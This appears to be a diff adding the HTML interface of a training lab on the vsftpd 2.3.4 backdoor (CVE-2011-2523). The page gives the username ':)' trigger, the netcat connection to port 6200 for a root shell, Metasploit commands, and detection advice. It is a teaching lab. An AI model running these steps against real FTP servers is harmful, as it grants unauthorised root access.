@@ -1,0 +1,248 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>vsftpd 2.3.4 Backdoor Exploitation Lab</title>
+    <link rel="stylesheet" href="style.css">
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=Roboto:wght@300;400;500&display=swap" rel="stylesheet">
+</head>
+<body>
+    <div class="container">
+        <!-- Header -->
+        <header class="header">
+            <h1 class="main-title">
+                <span class="title-icon">🔓</span>
+                vsftpd 2.3.4 Backdoor Lab
+            </h1>
+            <div class="subtitle">CVE-2011-2523 | FTP Service Backdoor Exploitation</div>
+        </header>
+
+        <!-- Main Content Grid -->
+        <div class="content-grid">
+            <!-- Left Column: Attacker Notes -->
+            <div class="column left-column">
+                <div class="panel">
+                    <h2 class="panel-title">🔍 ATTACKER NOTES & RESOURCES</h2>
+                    <div class="panel-content">
+                        <div class="info-section">
+                            <h3>Vulnerability Details</h3>
+                            <p>The vsftpd 2.3.4 backdoor was maliciously added to the official download between June 30 and July 1, 2011.</p>
+                            <ul>
+                                <li><strong>CVE:</strong> CVE-2011-2523</li>
+                                <li><strong>CVSS:</strong> 10.0 (Critical)</li>
+                                <li><strong>Type:</strong> Backdoor/RCE</li>
+                            </ul>
+                        </div>
+                        
+                        <div class="info-section">
+                            <h3>Exploitation Hints</h3>
+                            <div class="code-block">
+                                <div class="code-header">Trigger Mechanism:</div>
+                                <code>Username ending with :)</code>
+                            </div>
+                            <div class="code-block">
+                                <div class="code-header">Backdoor Port:</div>
+                                <code>6200/tcp</code>
+                            </div>
+                        </div>
+
+                        <div class="info-section">
+                            <h3>Example Commands</h3>
+                            <div class="code-block">
+                                <div class="code-header">Manual Exploitation:</div>
+                                <pre><code># Connect to FTP
+ftp &lt;TARGET_IP&gt;
+Username: user:)
+Password: [anything]
+
+# Connect to backdoor
+nc &lt;TARGET_IP&gt; 6200</code></pre>
+                            </div>
+                            
+                            <div class="code-block">
+                                <div class="code-header">Metasploit Module:</div>
+                                <pre><code>use exploit/unix/ftp/vsftpd_234_backdoor
+set RHOST &lt;TARGET_IP&gt;
+exploit</code></pre>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Middle Column: Main Control -->
+            <div class="column middle-column">
+                <div class="panel main-panel">
+                    <h2 class="panel-title">⚡ EXERCISE CONTROL CENTER</h2>
+                    
+                    <div class="description-box">
+                        <div class="warning-badge">⚠️ EDUCATIONAL PURPOSE ONLY</div>
+                        <p>This lab runs a vulnerable vsftpd 2.3.4 FTP server with an intentional backdoor vulnerability.</p>
+                        <p><strong>Objective:</strong> Exploit the authentication backdoor to gain root shell access on the target system.</p>
+                        <div class="difficulty-badge">Difficulty: Beginner</div>
+                    </div>
+
+                    <!-- Control Section -->
+                    <div class="control-section">
+                        <button id="startBtn" class="btn btn-primary">
+                            <span class="btn-icon">🚀</span>
+                            <span class="btn-text">DEPLOY VULNERABLE TARGET</span>
+                        </button>
+                    </div>
+
+                    <!-- Status Display (Initially Hidden) -->
+                    <div id="statusArea" class="status-area" style="display: none;">
+                        <div class="status-card">
+                            <div class="status-header">
+                                <span class="status-indicator active"></span>
+                                <span class="status-text">TARGET ACTIVE</span>
+                            </div>
+                            
+                            <div id="ipDisplay" class="ip-display">
+                                <label>TARGET IP:</label>
+                                <div class="ip-container">
+                                    <input type="text" id="ipAddress" class="ip-input" readonly>
+                                    <button id="copyBtn" class="btn-copy" title="Copy IP">📋</button>
+                                </div>
+                            </div>
+
+                            <div class="service-status">
+                                <div class="service-item">
+                                    <span class="service-icon">✅</span>
+                                    FTP Service (Port 21): <span class="status-running">RUNNING</span>
+                                </div>
+                                <div class="service-item">
+                                    <span class="service-icon">🔓</span>
+                                    Backdoor Port (6200): <span class="status-ready">READY</span>
+                                </div>
+                            </div>
+
+                            <div class="container-info">
+                                <small>Container ID: <span id="containerId"></span></small>
+                            </div>
+                        </div>
+
+                        <div class="action-buttons">
+                            <button id="stopBtn" class="btn btn-danger">
+                                <span class="btn-icon">⏹️</span>
+                                STOP EXERCISE
+                            </button>
+                            <button id="resetBtn" class="btn btn-warning">
+                                <span class="btn-icon">🔄</span>
+                                RESET
+                            </button>
+                        </div>
+                    </div>
+
+                    <!-- Instructions Panel -->
+                    <div class="instructions-panel">
+                        <h3>📋 Exploitation Steps</h3>
+                        <ol>
+                            <li>Click "DEPLOY VULNERABLE TARGET" to start the container</li>
+                            <li>Copy the target IP address</li>
+                            <li>From your Kali Linux machine, connect to FTP:
+                                <code>ftp &lt;TARGET_IP&gt;</code>
+                            </li>
+                            <li>Use username ending with ':)' to trigger backdoor:
+                                <code>Username: test:)</code>
+                            </li>
+                            <li>Connect to backdoor shell on port 6200:
+                                <code>nc &lt;TARGET_IP&gt; 6200</code>
+                            </li>
+                            <li>Enjoy your root shell! 🎉</li>
+                        </ol>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Right Column: Documentation -->
+            <div class="column right-column">
+                <div class="panel">
+                    <h2 class="panel-title">📚 TARGET DOCUMENTATION</h2>
+                    <div class="panel-content">
+                        <div class="info-section">
+                            <h3>System Information</h3>
+                            <table class="info-table">
+                                <tr>
+                                    <td><strong>OS:</strong></td>
+                                    <td>Debian Jessie</td>
+                                </tr>
+                                <tr>
+                                    <td><strong>FTP Server:</strong></td>
+                                    <td>vsftpd 2.3.4</td>
+                                </tr>
+                                <tr>
+                                    <td><strong>Architecture:</strong></td>
+                                    <td>x86_64</td>
+                                </tr>
+                                <tr>
+                                    <td><strong>Backdoor Trigger:</strong></td>
+                                    <td>Username suffix ':)'</td>
+                                </tr>
+                                <tr>
+                                    <td><strong>Backdoor Port:</strong></td>
+                                    <td>6200/tcp</td>
+                                </tr>
+                            </table>
+                        </div>
+
+                        <div class="info-section">
+                            <h3>Network Diagram</h3>
+                            <div class="network-diagram">
+                                <pre>
+┌─────────────┐
+│ Kali Linux  │
+│  (Attacker) │
+└──────┬──────┘
+       │
+    FTP:21
+       ↓
+┌─────────────┐
+│  vsftpd     │
+│   2.3.4     │
+│  (Target)   │
+└─────────────┘
+       ↓
+   Shell:6200
+       ↓
+   [Root Access]
+                                </pre>
+                            </div>
+                        </div>
+
+                        <div class="info-section">
+                            <h3>Useful Links</h3>
+                            <ul class="link-list">
+                                <li><a href="https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2011-2523" target="_blank">CVE-2011-2523 Details</a></li>
+                                <li><a href="https://www.rapid7.com/db/modules/exploit/unix/ftp/vsftpd_234_backdoor/" target="_blank">Metasploit Module</a></li>
+                                <li><a href="https://github.com/rapid7/metasploit-framework/blob/master/modules/exploits/unix/ftp/vsftpd_234_backdoor.rb" target="_blank">Exploit Source Code</a></li>
+                            </ul>
+                        </div>
+
+                        <div class="info-section">
+                            <h3>Detection & Prevention</h3>
+                            <ul>
+                                <li>Monitor for connections to port 6200</li>
+                                <li>Check FTP logs for ':)' in usernames</li>
+                                <li>Update to vsftpd 2.3.5 or later</li>
+                                <li>Use SFTP instead of FTP</li>
+                            </ul>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Footer -->
+        <footer class="footer">
+            <p>🔒 Security Lab Environment | For Educational Purposes Only | Use Responsibly</p>
+        </footer>
+    </div>
+
+    <!-- Status Message Toast -->
+    <div id="statusMessage" class="status-message"></div>
+
+    <script src="script.js"></script>
+</body>
+</html>
